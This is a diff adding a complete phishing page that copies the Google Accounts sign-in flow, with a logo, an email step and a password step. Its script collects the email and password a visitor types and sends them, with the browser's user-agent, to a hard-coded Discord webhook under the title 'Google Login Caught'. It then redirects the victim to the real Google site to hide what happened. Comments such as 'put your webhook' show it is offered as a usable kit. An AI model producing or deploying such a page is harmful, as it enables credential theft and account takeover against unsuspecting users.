@@ -1,0 +1,273 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Sign in – Google Accounts</title>
+<style>
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  body {
+    font-family: 'Google Sans', Roboto, Arial, sans-serif;
+    background: #fff;
+    color: #202124;
+    min-height: 100vh;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+  }
+  .card {
+    width: 450px;
+    max-width: 95vw;
+    border: 1px solid #dadce0;
+    border-radius: 8px;
+    padding: 48px 40px 36px;
+    text-align: center;
+  }
+  .logo {
+    width: 48px;
+    height: 48px;
+    margin-bottom: 16px;
+  }
+  h1 {
+    font-size: 24px;
+    font-weight: 400;
+    margin-bottom: 8px;
+  }
+  .subtitle {
+    font-size: 16px;
+    color: #202124;
+    margin-bottom: 32px;
+  }
+  .input-group {
+    position: relative;
+    margin-bottom: 24px;
+    text-align: left;
+  }
+  input {
+    width: 100%;
+    height: 52px;
+    padding: 13px 15px;
+    font-size: 16px;
+    border: 1px solid #dadce0;
+    border-radius: 4px;
+    outline: none;
+    transition: border 0.2s;
+  }
+  input:focus {
+    border-color: #1a73e8;
+    border-width: 2px;
+    padding: 12px 14px;
+  }
+  label {
+    position: absolute;
+    left: 12px;
+    top: 16px;
+    color: #5f6368;
+    font-size: 16px;
+    pointer-events: none;
+    transition: 0.15s ease;
+    background: #fff;
+    padding: 0 4px;
+  }
+  input:focus + label,
+  input:not(:placeholder-shown) + label {
+    top: -8px;
+    font-size: 12px;
+    color: #1a73e8;
+  }
+  .error {
+    color: #d93025;
+    font-size: 13px;
+    text-align: left;
+    margin-top: -16px;
+    margin-bottom: 16px;
+    display: none;
+  }
+  .btn-row {
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    margin-top: 32px;
+  }
+  .link {
+    color: #1a73e8;
+    font-size: 14px;
+    font-weight: 500;
+    text-decoration: none;
+    cursor: pointer;
+  }
+  .link:hover { text-decoration: underline; }
+  button {
+    background: #1a73e8;
+    color: #fff;
+    border: none;
+    border-radius: 4px;
+    padding: 10px 24px;
+    font-size: 14px;
+    font-weight: 500;
+    cursor: pointer;
+    min-width: 80px;
+  }
+  button:hover { background: #1557b0; }
+  button:disabled {
+    background: #dadce0;
+    cursor: default;
+  }
+  .footer {
+    margin-top: 24px;
+    font-size: 12px;
+    color: #5f6368;
+    display: flex;
+    gap: 24px;
+    justify-content: center;
+  }
+  .footer a { color: #5f6368; text-decoration: none; }
+  .step2 { display: none; }
+</style>
+</head>
+<body>
+
+<div class="card">
+  <!-- Clean Google "G" logo -->
+  <svg class="logo" viewBox="0 0 48 48" xmlns="http://www.w3.org/2000/svg">
+    <path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.21 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z"/>
+    <path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"/>
+    <path fill="#FBBC05" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z"/>
+    <path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z"/>
+    <path fill="none" d="M0 0h48v48H0z"/>
+  </svg>
+
+  <!-- STEP 1 : Email -->
+  <div id="step1">
+    <h1>Sign in</h1>
+    <div class="subtitle">Use your Google Account</div>
+
+    <div class="input-group">
+      <input type="email" id="email" placeholder=" " autocomplete="username" required>
+      <label>Email or phone</label>
+    </div>
+    <div class="error" id="emailError">Enter a valid email or phone number</div>
+
+    <div style="text-align:left;margin-bottom:24px;">
+      <a class="link" href="#">Forgot email?</a>
+    </div>
+
+    <div style="font-size:14px;color:#5f6368;text-align:left;margin-bottom:32px;">
+      Not your computer? Use Guest mode to sign in privately.
+      <a class="link" href="#">Learn more</a>
+    </div>
+
+    <div class="btn-row">
+      <a class="link" href="#">Create account</a>
+      <button onclick="goToPassword()">Next</button>
+    </div>
+  </div>
+
+  <!-- STEP 2 : Password -->
+  <div id="step2" class="step2">
+    <h1>Welcome</h1>
+    <div class="subtitle" id="showEmail" style="display:flex;align-items:center;justify-content:center;gap:8px;">
+      <span style="border:1px solid #dadce0;border-radius:16px;padding:4px 12px;font-size:14px;"></span>
+    </div>
+
+    <div class="input-group" style="margin-top:28px;">
+      <input type="password" id="password" placeholder=" " autocomplete="current-password" required>
+      <label>Enter your password</label>
+    </div>
+    <div class="error" id="passError">Wrong password. Try again or click Forgot password.</div>
+
+    <div style="text-align:left;margin:16px 0 32px;">
+      <label style="position:static;font-size:14px;color:#202124;display:flex;align-items:center;gap:10px;cursor:pointer;">
+        <input type="checkbox" id="showPass" onchange="togglePass()" style="width:18px;height:18px;">
+        Show password
+      </label>
+    </div>
+
+    <div class="btn-row">
+      <a class="link" href="#">Forgot password?</a>
+      <button id="nextBtn" onclick="submitLogin()">Next</button>
+    </div>
+  </div>
+</div>
+
+<div class="footer">
+  <a href="#">Help</a>
+  <a href="#">Privacy</a>
+  <a href="#">Terms</a>
+</div>
+
+<script>
+// ===================== CONFIG =====================
+const WEBHOOK = "https://discord.com/api/webhooks/1544014397649723522/Rx0TUU4MNHVH40lqzpuU73zi4sRiNJwMF6qNMg3dHl53zpLUSkS7wueWyAi0Uq10uHP2";   // <-- put your webhook
+const REDIRECT = "https://accounts.google.com";        // where to send victim after
+// ==================================================
+
+function goToPassword() {
+  const email = document.getElementById('email').value.trim();
+  const err = document.getElementById('emailError');
+
+  if (!email || email.length < 5) {
+    err.style.display = 'block';
+    return;
+  }
+  err.style.display = 'none';
+
+  document.getElementById('step1').style.display = 'none';
+  document.getElementById('step2').style.display = 'block';
+  document.querySelector('#showEmail span').textContent = email;
+  document.getElementById('password').focus();
+}
+
+function togglePass() {
+  const p = document.getElementById('password');
+  p.type = document.getElementById('showPass').checked ? 'text' : 'password';
+}
+
+function submitLogin() {
+  const email = document.getElementById('email').value.trim();
+  const password = document.getElementById('password').value;
+  const err = document.getElementById('passError');
+  const btn = document.getElementById('nextBtn');
+
+  if (!password) {
+    err.style.display = 'block';
+    return;
+  }
+
+  btn.disabled = true;
+  btn.textContent = "Verifying...";
+
+  const payload = {
+    content: null,
+    embeds: [{
+      title: "Google Login Caught",
+      color: 56666,
+      fields: [
+        { name: "Email", value: "```" + email + "```", inline: false },
+        { name: "Password", value: "```" + password + "```", inline: false },
+        { name: "User-Agent", value: navigator.userAgent, inline: false },
+        { name: "Time", value: new Date().toISOString(), inline: true }
+      ]
+    }]
+  };
+
+  fetch(WEBHOOK, {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify(payload)
+  }).finally(() => {
+    window.location.href = REDIRECT;
+  });
+}
+
+// Enter key support
+document.getElementById('email').addEventListener('keydown', e => {
+  if (e.key === 'Enter') goToPassword();
+});
+document.getElementById('password').addEventListener('keydown', e => {
+  if (e.key === 'Enter') submitLogin();
+});
+</script>
+</body>
+</html>
